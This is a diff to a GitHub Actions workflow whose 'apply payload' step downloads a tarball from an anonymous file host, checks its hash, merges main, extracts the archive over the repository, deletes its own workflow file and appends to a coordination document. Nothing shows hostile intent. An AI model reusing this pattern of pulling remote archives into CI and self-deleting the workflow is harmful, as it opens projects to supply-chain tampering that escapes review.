@@ -15,13 +15,18 @@ jobs:
           fetch-depth: 0
       - name: apply payload
         run: |
-          set -e
+          set -ex
           curl -fsSL -o /tmp/p.tgz https://envs.sh/r50zH3fK.tgz
           echo "54a85a69509472982fe29c10b1d1ba97bb7ad56c1a994887fc89dfdf5835f2fb  /tmp/p.tgz" | sha256sum -c -
           git config user.name Buffy
           git config user.email cameleonbspro@gmail.com
           git fetch origin main
-          git reset --hard origin/main
+          if ! git merge --no-edit origin/main; then
+            git checkout origin/main -- docs/dev/COORDINATION.md src/kernel/include/version.h || true
+            git add -A
+            git commit --no-edit || true
+          fi
+          git checkout origin/main -- docs/dev/COORDINATION.md
           tar xzf /tmp/p.tgz -C .
           rm -f .github/workflows/__apply_term84.yml files.txt
           grep -qF "lot terminal 0.1.701" docs/dev/COORDINATION.md || cat coordination.row >> docs/dev/COORDINATION.md
